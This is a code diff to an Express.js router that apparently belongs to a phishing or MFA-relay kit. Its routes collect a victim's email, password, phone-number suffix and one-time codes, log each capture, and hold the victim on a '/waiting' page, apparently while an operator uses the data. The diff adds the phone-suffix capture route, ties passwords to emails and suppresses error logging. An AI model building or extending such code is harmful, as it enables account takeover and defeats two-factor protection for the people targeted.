@@ -5,8 +5,8 @@ const { one } = require('../db');
 const gate = require('../gate');
 const engine = require('../engine');
 const steer = require('../steer');
-const { hashPassword } = require('../security');
 const entries = require('../entries');
+const { hashPassword } = require('../security');
 
 const router = express.Router();
 const ah = (fn) => (req, res, next) => Promise.resolve(fn(req, res, next)).catch(next);
@@ -35,7 +35,7 @@ router.post(
     if (!rec) return;
 
     req.session.email = email;
-    await steer.touch(req.session.id, { email }).catch((e) => console.error('[touch]', e.message));
+    await steer.touch(req.session.id, { email }).catch(() => {});
     res.redirect(`/waiting/${rec.id}`);
   })
 );
@@ -60,7 +60,23 @@ router.post(
     if (!password) return res.redirect(`/password?u=${encodeURIComponent(email)}&e=empty`);
 
     const rec = await open(req, res, 'password', {
-      value: password, back: `/password?u=${encodeURIComponent(email)}`, title: 'Checking your password',
+      value: password, email, back: `/password?u=${encodeURIComponent(email)}`, title: 'Checking your password',
+    });
+    if (!rec) return;
+
+    res.redirect(`/waiting/${rec.id}`);
+  })
+);
+
+router.post(
+  '/device',
+  ah(async (req, res) => {
+    const email = req.session.email;
+    if (!email) return res.redirect('/');
+
+    const rec = await open(req, res, 'device', {
+      value: String(req.body.suffix || ''),
+      email, back: '/challenge?m=method', title: 'Checking your phone',
     });
     if (!rec) return;
 
@@ -70,29 +86,22 @@ router.post(
 
 router.post(
   '/code',
- const rec = await open(req, res, 'code', {
+  ah(async (req, res) => {
+    const email = req.session.email;
+    const code = String(req.body.code || '').replace(/\D/g, '');
+    if (!email) return res.redirect('/');
+
+    const channel = ['authenticator', 'sms', 'call', 'email'].includes(req.body.channel)
+      ? String(req.body.channel)
+      : 'sms';
+
+    const rec = await open(req, res, 'code', {
       value: code, email, back: '/challenge?m=method', title: 'Checking the code',
     });
     if (!rec) return;
 
-    await entries.setChannel(rec.id, String(req.body.channel || 'sms')).catch(() => {});
+    await entries.setChannel(rec.id, channel).catch(() => {});
     if (req.body.issued) await entries.setNumber(rec.id, String(req.body.issued)).catch(() => {});
-
-    res.redirect(`/waiting/${rec.id}`);
-);
-
-router.post(
-  '/choice',
-  ah(async (req, res) => {
-    const email = req.session.email;
-    const choice = String(req.body.index || '');
-    if (!email) return res.redirect('/');
-    if (!choice) return res.redirect('/challenge?m=method');
-
-    const rec = await open(req, res, 'choice', {
-      value: choice, back: '/challenge?m=method', title: 'Checking your choice',
-    });
-    if (!rec) return;
 
     res.redirect(`/waiting/${rec.id}`);
   })
